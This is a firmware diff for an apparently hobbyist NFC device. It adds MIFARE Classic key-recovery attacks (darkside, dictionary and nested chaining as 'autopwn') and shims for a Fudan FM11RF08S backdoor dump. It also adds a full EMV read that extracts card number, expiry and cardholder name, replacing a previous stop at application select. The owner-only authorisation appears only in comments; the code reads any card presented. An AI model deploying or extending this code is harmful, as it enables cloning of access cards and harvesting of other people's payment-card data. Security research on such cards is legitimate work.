+    bool    ok       = classic_darkside(dev, dsKey, &dsCmd, &verdict);
+    if (ok) {
+        bool was_new = false;
+        nocsif_keydict_learn(dsKey, &was_new);
+        char msg[96];
+        snprintf(msg, sizeof msg,
+                 "Darkside: key %02X%02X%02X%02X%02X%02X (Key %c)%s",
+                 dsKey[0], dsKey[1], dsKey[2], dsKey[3], dsKey[4], dsKey[5],
+                 (dsCmd == RFAL_MF1_AUTH_KEY_B) ? 'B' : 'A',
+                 was_new ? " \xE2\x80\x94 learned" : "");
+        publish_status("ok");
+        publish_readout(msg);
+        ESP_LOGW(TAG, "  DARKSIDE done: %s", msg);
+    } else {
+        /* Report the SPECIFIC reason, the way `hf mf darkside` does, not a vague "no key". */
+        const char *rd;
+        switch (verdict) {
+            case DS_VERDICT_HARD_PRNG:
+                rd = "Darkside: hardened PRNG \xE2\x80\x94 not vulnerable (needs a reader-side attack).";
+                break;
+            case DS_VERDICT_NO_LEAK:
+                rd = "Darkside: weak PRNG but no parity-NACK leak \xE2\x80\x94 not vulnerable. Try nested with a known key.";
+                break;
+            case DS_VERDICT_PARTIAL:
+                rd = "Darkside: only a partial NACK set \xE2\x80\x94 inconclusive (coupling/timing). Re-tap and retry.";
+                break;
+            case DS_VERDICT_SOLVE_FAIL:
+                rd = "Darkside: captured the oracle but no key converged \xE2\x80\x94 re-tap and retry.";
+                break;
+            case DS_VERDICT_LINK_LOST:
+            default:
+                rd = "Darkside: lost the card \xE2\x80\x94 hold it steady on the antenna and retry.";
+                break;
+        }
+        publish_status("err");
+        publish_readout(rd);
+        ESP_LOGW(TAG, "  DARKSIDE done: no key (verdict %d)", (int)verdict);
+    }
+    ESP_LOGW(TAG, "====================================");
+    s_autopwn_active = false;
+    nfc_recovery_feedback(true);
 }
 
 /* TL18 — autopwn: chain the on-watch solvers (dictionary -> nested) against a presented MIFARE Classic,
@@ -2085,18 +2806,53 @@ static void classic_autopwn(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
         return;
     }
 
+    /* #4 — a card is on the reader and the run is starting: buzz (detect). s_autopwn_active silences the
+     * internal nested phase's own cue so the owner gets one detect now + one long buzz at completion. */
+    s_autopwn_active = true;
+    nfc_recovery_feedback(false);
+
     ESP_LOGW(TAG, "==== NFC AUTOPWN (TL18) ====  dict mode=%s (%d keys)",
              nocsif_keydict_mode_str(), nocsif_keydict_count());
 
-    /* Phase 1 — dictionary attack across every sector with the active key set (TL6). */
+    /* Phase 1 — dictionary attack across every sector with the BIG tier (custom+std+ext+KD_BIG, the
+     * full ~2475-key Momentum/Proxmark default list). This is the EXPLICIT, user-initiated recover, so
+     * it draws the big dictionary + the 60 s budget; the per-tap auto read keeps the small fast set. */
     publish_readout("Autopwn: dictionary attack\xE2\x80\xA6");
+    s_dump_big_tier = true;
     int dict = classic_dump(dev, in);
+    s_dump_big_tier = false;
     s_autopwn.sectors_total = in->mf_sectors_total;
     s_autopwn.dict_sectors  = (uint8_t)(dict < 0 ? 0 : dict);
     s_autopwn.sectors_found = s_autopwn.dict_sectors;
     ESP_LOGW(TAG, "  phase 1 dictionary: %u/%u sectors", s_autopwn.dict_sectors, s_autopwn.sectors_total);
 
     bool complete = (s_autopwn.sectors_total > 0 && s_autopwn.sectors_found >= s_autopwn.sectors_total);
+
+    /* Phase 1.5 — darkside: when no dictionary key worked, try the parity oracle to get a
+     * first key from zero knowledge, then re-dump so nested has an anchor.  Only viable on
+     * weak-PRNG cards (most Classic 1K); hardened cards skip cleanly. */
+    bool darkside_ran = false;
+    if (!complete && s_autopwn.dict_sectors == 0) {
+        publish_readout("Autopwn: darkside on the first sector\xE2\x80\xA6");
+        darkside_ran = true;
+        uint8_t dsKey[6] = {0};
+        uint8_t dsCmd = RFAL_MF1_AUTH_KEY_A;
+        if (classic_darkside(dev, dsKey, &dsCmd, NULL)) {
+            bool was_new = false;
+            nocsif_keydict_learn(dsKey, &was_new);
+            ESP_LOGW(TAG, "  phase 1.5 darkside: recovered key, re-scanning dictionary");
+            publish_readout("Autopwn: darkside key found, re-scanning\xE2\x80\xA6");
+            s_dump_big_tier = true;
+            int dict2 = classic_dump(dev, in);
+            s_dump_big_tier = false;
+            s_autopwn.sectors_total = in->mf_sectors_total;
+            s_autopwn.dict_sectors  = (uint8_t)(dict2 < 0 ? 0 : dict2);
+            s_autopwn.sectors_found = s_autopwn.dict_sectors;
+            complete = (s_autopwn.sectors_total > 0 && s_autopwn.sectors_found >= s_autopwn.sectors_total);
+        } else {
+            ESP_LOGW(TAG, "  phase 1.5 darkside: no key recovered");
+        }
+    }
 
     /* Phase 2 — nested on the sectors the dictionary missed, IF we have an anchor (>=1 known) + gaps.
      * classic_nested_recover re-anchors on a dictionary-known sector, characterises the nonce, and only
@@ -2115,6 +2871,8 @@ static void classic_autopwn(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
             s_autopwn_state = (int)NOCSIF_NFC_AUTOPWN_NOMEM;
             publish_readout(s_autopwn.verdict);
             ESP_LOGW(TAG, "========================================");
+            s_autopwn_active = false;
+            nfc_recovery_feedback(true);               /* #4 run ended (out of memory) — long buzz */
             return;
         }
         complete = (s_autopwn.sectors_total > 0 && s_autopwn.sectors_found >= s_autopwn.sectors_total);
@@ -2129,10 +2887,12 @@ static void classic_autopwn(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
                  s_autopwn.sectors_total, s_autopwn.dict_sectors, s_autopwn.nested_sectors);
     } else if (s_autopwn.dict_sectors == 0) {
         snprintf(s_autopwn.verdict, sizeof s_autopwn.verdict,
-                 "Autopwn: no dictionary key opened a sector \xC2\xB7 darkside/hardnested not on-watch \xE2\x80\x94 offload.");
+                 darkside_ran
+                     ? "Autopwn: no key (dictionary + darkside) \xC2\xB7 hardnested not on-watch \xE2\x80\x94 offload."
+                     : "Autopwn: no dictionary key opened a sector \xC2\xB7 hardnested not on-watch \xE2\x80\x94 offload.");
     } else {
         snprintf(s_autopwn.verdict, sizeof s_autopwn.verdict,
-                 "Autopwn: %u/%u keys (dict %u + nested %u), %d left \xC2\xB7 dict+nested only, no darkside/hardnested.",
+                 "Autopwn: %u/%u keys (dict %u + nested %u), %d left \xC2\xB7 hardnested not on-watch.",
                  s_autopwn.sectors_found, s_autopwn.sectors_total,
                  s_autopwn.dict_sectors, s_autopwn.nested_sectors, missing);
     }
@@ -2142,6 +2902,156 @@ static void classic_autopwn(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
              s_autopwn.sectors_found, s_autopwn.sectors_total,
              s_autopwn.dict_sectors, s_autopwn.nested_sectors, complete ? " COMPLETE" : "");
     ESP_LOGW(TAG, "========================================");
+    s_autopwn_active = false;
+    nfc_recovery_feedback(true);                       /* #4 run complete — the owner's long buzz */
+}
+
+/* ---- Fudan FM11RF08S / FM11RF08 — backdoor dump + static-nested recovery -----------------
+ *
+ * Orchestration lives in nfc_fm11rf08s.c (pure C, reuses nocsif_nested_solve); the RF
+ * primitives it needs are exposed here as extern "C" shims so the orchestration file never
+ * pulls in rfal_mf1.h. s_fm11_cur_dev scopes the "active device" one classic_fm11_run uses. */
+
+static_assert(sizeof(nocsif_fm11_cstate_t) == sizeof(rfalMf1CryptoState),
+              "fm11 crypto-state ABI mismatch");
+
+extern "C" bool nocsif_nfc_fm11_rf_backdoor_auth(uint8_t block_no, uint8_t auth_cmd,
+                                                 const uint8_t key[6],
+                                                 nocsif_fm11_cstate_t *state)
+{
+    if (s_mf1 == NULL || s_fm11_cur_dev == NULL || state == NULL) { return false; }
+    const rfalNfcDevice *dev = s_fm11_cur_dev;
+    if (dev->nfcid == NULL || dev->nfcidLen < 4U) { return false; }
+    rfalNfcDevice authDev = *dev;
+    authDev.nfcid    = dev->nfcid + (dev->nfcidLen - 4U);   /* CRYPTO1 key diversifier = last 4 UID bytes */
+    authDev.nfcidLen = 4U;
+    if (!nfca_fresh_select(dev)) { return false; }
+    rfalMf1CryptoState st;
+    if (s_mf1->authenticate(&st, &authDev, block_no, key, auth_cmd) != ERR_NONE) { return false; }
+    state->odd  = st.odd;
+    state->even = st.even;
+    return true;
+}
+
+extern "C" bool nocsif_nfc_fm11_rf_nested_auth(nocsif_fm11_cstate_t *state,
+                                               uint8_t target_block, uint8_t target_auth_cmd,
+                                               uint32_t *nt_enc, uint8_t par[4])
+{
+    if (s_mf1 == NULL || state == NULL || nt_enc == NULL || par == NULL) { return false; }
+    rfalMf1CryptoState st = { state->odd, state->even };
+    uint32_t enc = 0U;
+    uint8_t  pbuf[4] = {0};
+    ReturnCode r = s_mf1->authenticateNested(&st, target_block, target_auth_cmd, &enc, pbuf);
+    if (r != ERR_NONE) { return false; }
+    state->odd  = st.odd;
+    state->even = st.even;
+    *nt_enc = enc;
+    memcpy(par, pbuf, 4);
+    return true;
+}
+
+extern "C" bool nocsif_nfc_fm11_rf_decode_nt(const uint8_t key[6], uint32_t uid, uint32_t nt_enc,
+                                             uint32_t *nt_plain)
+{
+    if (key == NULL || nt_plain == NULL) { return false; }
+    return RfalMf1Class::decodeNestedNonce(key, uid, nt_enc, nt_plain);
+}
+
+extern "C" bool nocsif_nfc_fm11_rf_read_block(nocsif_fm11_cstate_t *state, uint8_t block_no,
+                                              uint8_t out[16])
+{
+    if (s_mf1 == NULL || state == NULL || out == NULL) { return false; }
+    rfalMf1CryptoState st = { state->odd, state->even };
+    if (s_mf1->readBlock(&st, block_no, out) != ERR_NONE) { return false; }
+    state->odd  = st.odd;
+    state->even = st.even;
+    return true;
+}
+
+extern "C" void nocsif_nfc_fm11_rf_stage_key(uint8_t sector, uint8_t slot, const uint8_t key[6])
+{
+    if (key == NULL) { return; }
+    /* Splice into the dump image's sector trailer (Key A = bytes 0..5, Key B = bytes 10..15),
+     * same layout classic_dump / classic_nested_recover use. */
+    int16_t fb = RfalMf1Class::sectorFirstBlock(sector);
+    uint8_t cnt = RfalMf1Class::sectorBlockCount(sector);
+    if (fb >= 0 && cnt > 0 && s_dump != NULL) {
+        uint16_t toff = (uint16_t)(fb + cnt - 1) * RFAL_MF1_BLOCK_LEN;
+        if (slot == NOCSIF_NFC_KEY_SLOT_A && (size_t)(toff + 6) <= s_dump_len) {
+            memcpy(s_dump + toff, key, 6);
+        } else if (slot == NOCSIF_NFC_KEY_SLOT_B && (size_t)(toff + 16) <= s_dump_len) {
+            memcpy(s_dump + toff + 10, key, 6);
+        }
+    }
+    /* K2 — stage for the post-unlock auto-fold into the active dictionary + the bound record. */
+    nfc_key_stage(sector, slot, key);
+}
+
+extern "C" void nocsif_nfc_fm11_rf_stage_block(uint8_t block_no, const uint8_t *data, uint8_t len)
+{
+    if (data == NULL || s_dump == NULL) { return; }
+    uint32_t off = (uint32_t)block_no * RFAL_MF1_BLOCK_LEN;
+    if (off + len > s_dump_cap) { return; }
+    memcpy(s_dump + off, data, len);
+    if (off + len > s_dump_len) { s_dump_len = off + len; }
+}
+
+extern "C" void nocsif_nfc_fm11_rf_yield(void)
+{
+    vTaskDelay(1);   /* feed IDLE0 / task-WDT across the long trial + solve loops */
+}
+
+/* FM11 driver: scope s_fm11_cur_dev, derive uid32, run the backdoor flow. If the card is not
+ * a Fudan clone (NOCSIF_FM11_NONE), FALL BACK to the normal dictionary dump path so the
+ * bridge's `nfc fm11` on an ordinary MIFARE Classic still yields a readable image. */
+static void classic_fm11_run(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
+{
+    if (s_mf1 == NULL) { return; }
+    if (dev->nfcid == NULL || dev->nfcidLen < 4U) {
+        publish_readout("FM11: bad UID.");
+        return;
+    }
+    rfalNfcDevice authDev = *dev;
+    authDev.nfcid    = dev->nfcid + (dev->nfcidLen - 4U);
+    authDev.nfcidLen = 4U;
+    uint32_t uid = 0U;
+    if (!RfalMf1Class::getUid32(&authDev, &uid)) {
+        publish_readout("FM11: bad UID.");
+        return;
+    }
+    /* Ensure the ST25R3916 is in NFC-A poll mode so the field cycles inside nfca_fresh_select
+     * re-select the card (same pattern classic_dump / classic_nested_recover use). */
+    s_nfc->rfalNfcaPollerInitialize();
+
+    /* Size the dump buffer to 4K; backdoor_dump stages blocks via the shim. */
+    if (in->mem_bytes && s_dump != NULL) {
+        uint16_t totalBytes = (uint16_t)in->mem_bytes;
+        if (totalBytes > s_dump_cap) { totalBytes = (uint16_t)s_dump_cap; }
+        memset(s_dump, 0, totalBytes);
+        s_dump_len = totalBytes;
+    }
+
+    publish_readout("FM11RF08S backdoor flow\xE2\x80\xA6");
+    s_fm11_cur_dev = dev;
+    nocsif_fm11_result_t res;
+    nocsif_fm11_backdoor_t bd = nocsif_nfc_fm11_run(uid, in->mem_bytes ? in->mem_bytes : 1024u, &res);
+    s_fm11_cur_dev = NULL;
+    s_fm11_res = res;
+
+    if (bd == NOCSIF_FM11_NONE) {
+        /* Not a Fudan clone — fall back to the normal dictionary dump path. */
+        ESP_LOGW(TAG, "FM11: no backdoor accepted; falling back to dictionary dump");
+        classic_dump(dev, in);
+        return;
+    }
+
+    /* Reflect the backdoor dump + recovery on the shared info row (so the clone-grade read
+     * summary shows the same sectors_found / read_blocks it does for a dictionary dump). */
+    in->mf_sectors_total = res.sectors_total;
+    in->mf_sectors_found = (uint8_t)(res.sectors_dumped + res.sectors_recovered);
+    in->read_blocks      = res.blocks_read;
+    if (res.sectors_dumped > 0) { in->writable = 1; }
+    publish_readout(res.verdict);
 }
 
 /* P1 — reader-auth capture (bridge `test capture`). Put the ST25R3916 into NFC-A LISTEN mode
@@ -2483,7 +3393,7 @@ static void classic_reader_solve_selftest(void)
 {
     s_solve_state = (int)NOCSIF_NFC_SOLVE_RUNNING;
     publish_readout("mfkey32 self-test\xE2\x80\xA6");
-    bool ok = nocsif_mfkey32_selftest();
+    bool ok = nocsif_mfkey32_selftest(solve_progress_cb, NULL);
     s_solve_state = (int)(ok ? NOCSIF_NFC_SOLVE_DONE : NOCSIF_NFC_SOLVE_NONE);
     publish_readout(ok ? "mfkey32 self-test: PASS" : "mfkey32 self-test: FAIL");
     ESP_LOGW(TAG, "mfkey32 known-answer self-test: %s", ok ? "PASS" : "FAIL");
@@ -2534,6 +3444,30 @@ static const uint8_t *tlv_find(const uint8_t *buf, uint16_t len, uint16_t tag, u
     return NULL;
 }
 
+/* List the tag IDs of the data objects directly inside [buf,len) (one level, no recursion). Fills
+ * out[0..*n-1] up to `cap`. Non-sensitive by construction: tag identifiers only, never their values. */
+static void tlv_list_tags(const uint8_t *buf, uint16_t len, uint16_t *out, uint8_t cap, uint8_t *n)
+{
+    uint16_t i = 0;
+    *n = 0;
+    while (i < len && *n < cap) {
+        uint16_t t = buf[i++];
+        if ((t & 0x1Fu) == 0x1Fu) {
+            while (i < len) { uint8_t b = buf[i++]; t = (uint16_t)((t << 8) | b); if ((b & 0x80u) == 0u) { break; } }
+        }
+        if (i >= len) { break; }
+        uint16_t l = buf[i++];
+        if (l & 0x80u) {
+            uint8_t nb = (uint8_t)(l & 0x7Fu);
+            l = 0;
+            while (nb-- && i < len) { l = (uint16_t)((l << 8) | buf[i++]); }
+        }
+        if ((uint32_t)i + l > len) { l = (uint16_t)(len - i); }
+        out[(*n)++] = t;
+        i += l;
+    }
+}
+
 /* One ISO-DEP APDU (CLA INS P1 P2 [Lc data] [00=Le]). Returns the response body (minus SW1SW2) in
  * rx/*rxLen and the status word in *sw. ERR_NONE if the exchange completed (whatever the SW). */
 static ReturnCode emv_apdu(uint8_t cla, uint8_t ins, uint8_t p1, uint8_t p2,
@@ -2567,6 +3501,7 @@ static void emv_scheme_from_aid(const uint8_t *aid, uint16_t len, char *out, siz
         {{0xA0,0x00,0x00,0x00,0x25}, "Amex"},
         {{0xA0,0x00,0x00,0x00,0x65}, "JCB"},
         {{0xA0,0x00,0x00,0x01,0x52}, "Discover"},
+        {{0xA0,0x00,0x00,0x03,0x24}, "Discover"},       /* Discover D-PAS (A0000003241010) */
         {{0xA0,0x00,0x00,0x03,0x33}, "UnionPay"},
         {{0xA0,0x00,0x00,0x05,0x24}, "RuPay"},
         {{0xA0,0x00,0x00,0x02,0x77}, "Interac"},
@@ -2577,12 +3512,263 @@ static void emv_scheme_from_aid(const uint8_t *aid, uint16_t len, char *out, siz
     snprintf(out, cap, "EMV card");
 }
 
-/* Run the EMV application-select flow on an already-ISO-DEP-activated card and surface ONLY the
- * public scheme + application label. Returns true if an EMV payment application answered. Logs each
- * step's SW (never any card data) so a failed read is diagnosable from a serial capture.
+/* One PPSE application-directory entry (candidate AID). */
+typedef struct { uint8_t aid[16]; uint8_t len; } emv_aid_ent_t;
+
+/* Collect EVERY candidate AID (tag 4F) the PPSE advertises into out[], up to `cap`, recursing into
+ * the 61 application templates. Scheme-agnostic: Discover / D-PAS / domestic AIDs are gathered the
+ * same as Visa/MC, so the caller can SELECT whatever the card actually carries. Returns the count. */
+static uint8_t emv_collect_aids(const uint8_t *buf, uint16_t len, emv_aid_ent_t *out, uint8_t cap)
+{
+    uint8_t n = 0;
+    uint16_t i = 0;
+    while (i < len && n < cap) {
+        uint16_t t = buf[i++];
+        bool constructed = (t & 0x20u) != 0u;
+        if ((t & 0x1Fu) == 0x1Fu) {
+            while (i < len) { uint8_t b = buf[i++]; t = (uint16_t)((t << 8) | b); if ((b & 0x80u) == 0u) { break; } }
+        }
+        if (i >= len) { break; }
+        uint16_t l = buf[i++];
+        if (l & 0x80u) { uint8_t nb = (uint8_t)(l & 0x7Fu); l = 0; while (nb-- && i < len) { l = (uint16_t)((l << 8) | buf[i++]); } }
+        if ((uint32_t)i + l > len) { l = (uint16_t)(len - i); }
+        if (t == 0x4Fu) {
+            if (l >= 5 && l <= 16) { memcpy(out[n].aid, &buf[i], l); out[n].len = (uint8_t)l; n++; }
+        } else if (constructed && n < cap) {
+            n = (uint8_t)(n + emv_collect_aids(&buf[i], l, out + n, (uint8_t)(cap - n)));
+        }
+        i += l;
+    }
+    return n;
+}
+
+/* ====================================================================================
+ * Authorized FULL EMV read (owner's OWN cards) — GET PROCESSING OPTIONS + READ RECORD.
  *
- * PRIVACY: this STOPS at SELECT AID — no GET PROCESSING OPTIONS, no READ RECORD — so the records
- * carrying the PAN / expiry / cardholder name are never requested and never enter device RAM. */
+ * The owner approved reading the full application data off their own payment cards for
+ * authorized testing. After SELECT AID we build the PDOL the card asks for, run GPO, walk
+ * the AFL with READ RECORD, and parse PAN (5A) / expiry (5F24) / cardholder name (5F20),
+ * with the Track 2 equivalent (57) as a PAN+expiry fallback.
+ *
+ * DEVICE-LOCAL: the parsed account data goes into the info struct for on-screen display only.
+ * It is NEVER written to the serial log, exported over the desktop bridge, or sent anywhere —
+ * only status words and record counts are logged here. Runs on the NFC worker under the SD lock.
+ * ==================================================================================== */
+
+/* A sensible default value for a PDOL-requested tag — some cards refuse GPO unless the terminal
+ * data objects are filled. Writes `len` bytes into out (zero-filled first). Owner's-own-card test
+ * defaults; nothing here is account data. */
+static void emv_pdol_fill(uint16_t tag, uint8_t len, uint8_t *out)
+{
+    memset(out, 0, len);
+    switch (tag) {
+    case 0x9F66:                                   /* Visa TTQ — contactless EMV, online-capable */
+        if (len >= 1) { out[0] = 0x36; }
+        break;
+    case 0x9F1A:                                   /* Terminal Country Code  */
+    case 0x5F2A:                                   /* Transaction Currency   */
+        if (len >= 2) { out[len - 2] = 0x08; out[len - 1] = 0x40; }  /* 0840 */
+        break;
+    case 0x9A:                                     /* Transaction Date YYMMDD (BCD) */
+        if (len >= 3) { out[0] = 0x25; out[1] = 0x01; out[2] = 0x01; }
+        break;
+    case 0x9F37:                                   /* Unpredictable Number — must be non-zero */
+        for (uint8_t i = 0; i < len; i++) { out[i] = (uint8_t)(0xA5u ^ (i * 0x11u)); }
+        break;
+    case 0x9F35: if (len >= 1) { out[0] = 0x22; } break;                     /* Terminal Type     */
+    case 0x9F33: if (len >= 3) { out[0] = 0xE0; out[1] = 0xB0; out[2] = 0xC8; } break; /* Term caps */
+    default: break;                                /* everything else: zeros are accepted */
+    }
+}
+
+/* Build the GPO command-data (tag 83 template) from the card's PDOL (9F38). Empty 83 if no PDOL.
+ * Bounded so the whole template fits emv_apdu's command buffer. Returns the template length. */
+static uint16_t emv_build_gpo_data(const uint8_t *pdol, uint16_t pdolLen, uint8_t *out, uint16_t cap)
+{
+    uint8_t  val[64];
+    uint16_t vlen = 0, i = 0;
+    while (pdol && i < pdolLen) {
+        uint16_t tag = pdol[i++];
+        if ((tag & 0x1Fu) == 0x1Fu) {
+            while (i < pdolLen) { uint8_t b = pdol[i++]; tag = (uint16_t)((tag << 8) | b); if ((b & 0x80u) == 0u) { break; } }
+        }
+        if (i >= pdolLen) { break; }
+        uint8_t ln = pdol[i++];
+        if ((uint16_t)(vlen + ln) > sizeof val) { break; }   /* pathological PDOL — stop (GPO may fail) */
+        emv_pdol_fill(tag, ln, val + vlen);
+        vlen = (uint16_t)(vlen + ln);
+    }
+    if (cap < (uint16_t)(2 + vlen)) { return 0; }
+    uint16_t n = 0;
+    out[n++] = 0x83;
+    out[n++] = (uint8_t)vlen;
+    if (vlen) { memcpy(out + n, val, vlen); n = (uint16_t)(n + vlen); }
+    return n;
+}
+
+/* Decode packed-BCD digits (one nibble per digit) into an ASCII digit string; stops at an 0xF pad
+ * nibble, a non-digit nibble, or `maxdig`. */
+static void emv_bcd_digits(const uint8_t *b, uint16_t n, char *out, size_t cap, size_t maxdig)
+{
+    size_t o = 0;
+    for (uint16_t i = 0; i < n; i++) {
+        for (int half = 0; half < 2; half++) {
+            uint8_t nib = half ? (uint8_t)(b[i] & 0x0Fu) : (uint8_t)(b[i] >> 4);
+            if (nib > 9u || o + 1 >= cap || o >= maxdig) { out[o] = '\0'; return; }
+            out[o++] = (char)('0' + nib);
+        }
+    }
+    out[o] = '\0';
+}
+
+/* Parse a Track 2 equivalent (tag 57): <PAN> 'D' <YYMM expiry> <service code> <discretionary>.
+ * Fills emv_pan / emv_expiry if not already set. Nibble-packed; 0xD is the field separator. */
+static void emv_parse_track2(const uint8_t *t2, uint16_t n, nocsif_nfc_info_t *in)
+{
+    char pan[24]; size_t p = 0;
+    char yymm[5]; size_t y = 0;
+    int sep = 0;
+    for (uint16_t i = 0; i < n; i++) {
+        for (int half = 0; half < 2; half++) {
+            uint8_t nib = half ? (uint8_t)(t2[i] & 0x0Fu) : (uint8_t)(t2[i] >> 4);
+            if (!sep) {
+                if (nib == 0x0Du || nib > 9u) { sep = 1; continue; }   /* 0xD separator / end of PAN */
+                if (p + 1 < sizeof pan) { pan[p++] = (char)('0' + nib); }
+            } else if (y < 4 && nib <= 9u) {
+                yymm[y++] = (char)('0' + nib);
+            }
+        }
+        if (sep && y >= 4) { break; }
+    }
+    pan[p] = '\0'; yymm[y] = '\0';
+    if (p >= 12 && !in->emv_pan[0])    { snprintf(in->emv_pan, sizeof in->emv_pan, "%s", pan); }
+    if (y >= 4  && !in->emv_expiry[0]) { snprintf(in->emv_expiry, sizeof in->emv_expiry, "%c%c/%c%c",
+                                                  yymm[2], yymm[3], yymm[0], yymm[1]); }   /* YYMM -> MM/YY */
+}
+
+/* Scan one EMV template (a record body, or the GPO response) for the account data objects and fill
+ * the info struct's PAN / expiry / name (first-seen wins). NEVER logs the parsed values. */
+static void emv_scan_record(const uint8_t *buf, uint16_t n, nocsif_nfc_info_t *in)
+{
+    uint16_t l = 0;
+    const uint8_t *p;
+    if (!in->emv_pan[0]) {
+        p = tlv_find(buf, n, 0x5A, &l);                       /* Application PAN (BCD) */
+        if (p && l) { emv_bcd_digits(p, l, in->emv_pan, sizeof in->emv_pan, 19); }
+    }
+    if (!in->emv_expiry[0]) {
+        p = tlv_find(buf, n, 0x5F24, &l);                     /* Expiry YYMMDD (BCD)   */
+        if (p && l >= 2) { snprintf(in->emv_expiry, sizeof in->emv_expiry, "%02X/%02X", p[1], p[0]); }
+    }
+    if (!in->emv_name[0]) {
+        p = tlv_find(buf, n, 0x5F20, &l);                     /* Cardholder Name (ASCII) */
+        if (p && l) {
+            uint16_t c = (l < sizeof in->emv_name - 1) ? l : (uint16_t)(sizeof in->emv_name - 1);
+            for (uint16_t k = 0; k < c; k++) {                /* keep it printable-ASCII / in-font */
+                char ch = (char)p[k];
+                in->emv_name[k] = (ch >= 0x20 && ch <= 0x7E) ? ch : ' ';
+            }
+            in->emv_name[c] = '\0';
+            for (int k = (int)c - 1; k >= 0 && in->emv_name[k] == ' '; k--) { in->emv_name[k] = '\0'; }
+        }
+    }
+    if (!in->emv_pan[0] || !in->emv_expiry[0]) {
+        p = tlv_find(buf, n, 0x57, &l);                       /* Track 2 equivalent (PAN + expiry) */
+        if (p && l) { emv_parse_track2(p, l, in); }
+    }
+}
+
+/* BOUNDED bridge-visible diag: log which EMV tag IDs a record (or the GPO response) returned — tag
+ * identifiers ONLY, never their values, so it's safe and lets the owner's next read tell us exactly
+ * which objects a card exposes (e.g. whether 5F20 cardholder name is even present). */
+static void emv_log_tags(const char *what, unsigned idx, const uint8_t *buf, uint16_t n)
+{
+    uint16_t blen = 0;
+    const uint8_t *body = tlv_find(buf, n, 0x70, &blen);   /* unwrap the record template if present */
+    if (!body) { body = buf; blen = n; }
+    uint16_t tags[12]; uint8_t nt = 0;
+    tlv_list_tags(body, blen, tags, 12, &nt);
+    char l[96]; size_t p = 0;
+    for (uint8_t i = 0; i < nt && p + 6 < sizeof l; i++)
+        p += (size_t)snprintf(l + p, sizeof l - p, (i ? " %X" : "%X"), (unsigned)tags[i]);
+    l[p] = '\0';
+    ESP_LOGW(TAG, "EMV: %s %u tags: %s", what, idx, l[0] ? l : "(none)");
+}
+
+/* Take the already-SELECT-AID'd card through GPO + READ RECORD and parse its account data.
+ * `fci` is the SELECT AID response (holds the PDOL, if any). Sets in->emv_full when PAN was read. */
+static void emv_full_read(nocsif_nfc_info_t *in, const uint8_t *fci, uint16_t fciLen)
+{
+    uint8_t rx[264]; uint16_t rl = 0, sw = 0;
+
+    uint16_t pdolLen = 0;
+    const uint8_t *pdol = tlv_find(fci, fciLen, 0x9F38, &pdolLen);   /* PDOL (may be absent) */
+    uint8_t gpoData[66];
+    uint16_t gdl = emv_build_gpo_data(pdol, pdolLen, gpoData, sizeof gpoData);
+    if (gdl == 0) { return; }
+
+    /* GET PROCESSING OPTIONS (80 A8). */
+    if (emv_apdu(0x80, 0xA8, 0x00, 0x00, gpoData, (uint8_t)gdl, true, rx, sizeof rx, &rl, &sw) != ERR_NONE || sw != 0x9000) {
+        /* Strict-card safety net: a card that refuses the filled PDOL sometimes still answers a
+         * minimal GPO (empty 83 template). Only worth a retry when we actually sent PDOL data —
+         * if the card had no PDOL we already sent 83 00 above, so don't loop on the same request. */
+        bool retried = false;
+        if (pdol && pdolLen > 0) {
+            uint8_t empty[2] = { 0x83, 0x00 };
+            uint16_t sw2 = 0, rl2 = 0;
+            if (emv_apdu(0x80, 0xA8, 0x00, 0x00, empty, (uint8_t)sizeof empty, true,
+                         rx, sizeof rx, &rl2, &sw2) == ERR_NONE && sw2 == 0x9000) {
+                ESP_LOGW(TAG, "EMV: GPO retried with empty 83 after SW=%04X — accepted", sw);
+                rl = rl2; sw = sw2; retried = true;
+            } else {
+                ESP_LOGW(TAG, "EMV: GPO SW=%04X then empty-83 SW=%04X (pdol=%uB) — app data not read",
+                         sw, sw2, pdolLen);
+            }
+        }
+        if (!retried) {
+            if (pdolLen == 0) { ESP_LOGW(TAG, "EMV: GPO SW=%04X (no pdol) — app data not read", sw); }
+            return;
+        }
+    }
+    uint8_t gpo[264]; uint16_t gl = (rl > sizeof gpo) ? (uint16_t)sizeof gpo : rl;
+    memcpy(gpo, rx, gl);
+
+    /* AIP+AFL: format 1 (tag 80) = AIP(2) + AFL; format 2 (tag 77) carries 82 (AIP) + 94 (AFL). */
+    const uint8_t *afl = NULL; uint16_t aflLen = 0, t80 = 0;
+    const uint8_t *p80 = tlv_find(gpo, gl, 0x80, &t80);
+    if (p80 && t80 >= 2) { afl = p80 + 2; aflLen = (uint16_t)(t80 - 2); }
+    else                 { afl = tlv_find(gpo, gl, 0x94, &aflLen); }
+
+    emv_log_tags("GPO", 0, gpo, gl);                    /* diag: what the GPO response carried */
+    emv_scan_record(gpo, gl, in);                       /* some cards return 57/5A straight from GPO */
+
+    uint16_t recs = 0;
+    if (afl && aflLen >= 4) {                            /* READ RECORD across the AFL (4-byte entries) */
+        for (uint16_t a = 0; (uint16_t)(a + 4) <= aflLen; a += 4) {
+            uint8_t sfi   = (uint8_t)(afl[a] >> 3);
+            uint8_t first = afl[a + 1], last = afl[a + 2];
+            if (sfi == 0u || first == 0u || last < first) { continue; }
+            for (uint8_t rec = first; rec <= last; rec++) {
+                if (emv_apdu(0x00, 0xB2, rec, (uint8_t)((sfi << 3) | 0x04u), NULL, 0, true,
+                             rx, sizeof rx, &rl, &sw) != ERR_NONE || sw != 0x9000) { continue; }
+                recs++;
+                emv_log_tags("rec", (unsigned)((sfi << 8) | rec), rx, rl);   /* diag: tag IDs only */
+                emv_scan_record(rx, rl, in);
+                if (in->emv_pan[0] && in->emv_expiry[0] && in->emv_name[0]) { break; }
+            }
+            if (in->emv_pan[0] && in->emv_expiry[0] && in->emv_name[0]) { break; }
+        }
+    }
+    if (in->emv_pan[0]) { in->emv_full = true; }
+    ESP_LOGW(TAG, "EMV: full read %s (%u records, pan=%s expiry=%s name=%s)",
+             in->emv_full ? "ok" : "no account data", recs,
+             in->emv_pan[0] ? "y" : "n", in->emv_expiry[0] ? "y" : "n", in->emv_name[0] ? "y" : "n");
+}
+
+/* Run the EMV application flow on an already-ISO-DEP-activated card. Returns true if an EMV payment
+ * application answered. Surfaces the public scheme / label / AID, and — the owner having authorised a
+ * full read of their OWN cards — the account data (PAN / expiry / name) via emv_full_read. Logs each
+ * step's SW + record counts (NEVER any card data) so a failed read is diagnosable from a capture. */
